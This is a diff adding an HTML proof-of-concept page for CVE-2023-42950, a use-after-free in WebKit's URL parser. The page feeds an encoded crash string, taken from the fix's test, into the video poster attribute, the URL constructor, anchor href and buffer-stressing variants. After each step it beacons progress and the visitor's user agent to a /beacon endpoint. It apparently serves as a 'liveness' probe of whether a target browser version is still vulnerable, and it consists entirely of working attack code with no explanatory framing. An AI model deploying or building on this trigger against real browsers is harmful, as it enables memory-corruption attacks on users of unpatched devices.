@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V958A CVE-2023-42950 URLParser UAF liveness (A)</title>
+</head><body>
+<pre id="out">V958A - CVE-2023-42950 (bug 263682, fixed 2.44.0): heap-use-after-free in WTF::URLParser::parse (StringView over m_asciiBuffer invalidated by appendToASCIIBuffer reallocation). Step-beaconed liveness on 14.20.</pre>
+<video id="myvideo" preload="metadata"></video>
+<script>
+(function(){
+  'use strict';
+  var out=document.getElementById('out');
+  function say(s){ try{ out.textContent+='\n'+s; }catch(e){} }
+  var run="r"+Date.now().toString(36)+"-"+Math.random().toString(36).slice(2,8);
+  function bks(stage,body){ var msg=String(body==null?'':body).slice(0,900);
+    try{ var x=new XMLHttpRequest(); x.open('POST','/beacon/V958A-'+stage+'/'+run,false);
+      x.setRequestHeader('Content-Type','text/plain;charset=utf-8'); x.send(msg);}catch(e){}
+    say(stage+': '+msg);
+  }
+  function err(e){ return (e&&e.name)?(e.name+'|'+String(e.message||'').slice(0,160)):String(e); }
+  bks('L','loaded; ua='+navigator.userAgent);
+  /* Exact PoC from fix test (crash-urlparse-staleptr-stringview-to-vector.html) */
+  var poc = String.fromCharCode(117,67,45,112,50,57,122,86,51,72,81,67,110,100,111,43,58,74); /* uC-p29zV3HQCndo+:J */
+  bks('POC','str='+poc+',len='+poc.length);
+
+  /* S1: video.poster (original sink) */
+  bks('S1-PRE','myvideo.poster=poc');
+  try{ document.getElementById('myvideo').poster = "" + poc + ""; bks('S1-OK','poster set='+document.getElementById('myvideo').poster.slice(0,80)); }
+  catch(e){ bks('S1-THROW',err(e)); }
+
+  /* S2: new URL() */
+  bks('S2-PRE','new URL(poc,"http://example.com/")');
+  try{ var u=new URL(poc, 'http://example.com/'); bks('S2-OK','href='+u.href.slice(0,120)+',proto='+u.protocol); }
+  catch(e){ bks('S2-THROW',err(e)); }
+
+  /* S3: URL with scheme-like prefix variants to stress buffer growth around ':' append */
+  var variants=[
+    'a'.repeat(1)+'+:x',
+    'a'.repeat(15)+'+:x',
+    'abcdefghijklmno+:x',
+    poc,
+    'A'.repeat(31)+'+:z'
+  ];
+  bks('S3-PRE','variants='+variants.length);
+  var ok=0,th=0;
+  for(var i=0;i<variants.length;i++){
+    try{ new URL(variants[i], 'http://example.com/'); ok++; }catch(e){ th++; }
+  }
+  bks('S3-OK','ok='+ok+',th='+th);
+
+  /* S4: anchor href / <a> */
+  bks('S4-PRE','a.href=poc');
+  try{ var a=document.createElement('a'); a.href=poc; bks('S4-OK','href='+a.href.slice(0,120)+',proto='+a.protocol); }
+  catch(e){ bks('S4-THROW',err(e)); }
+
+  bks('DONE','complete');
+})();
+</script></body></html>
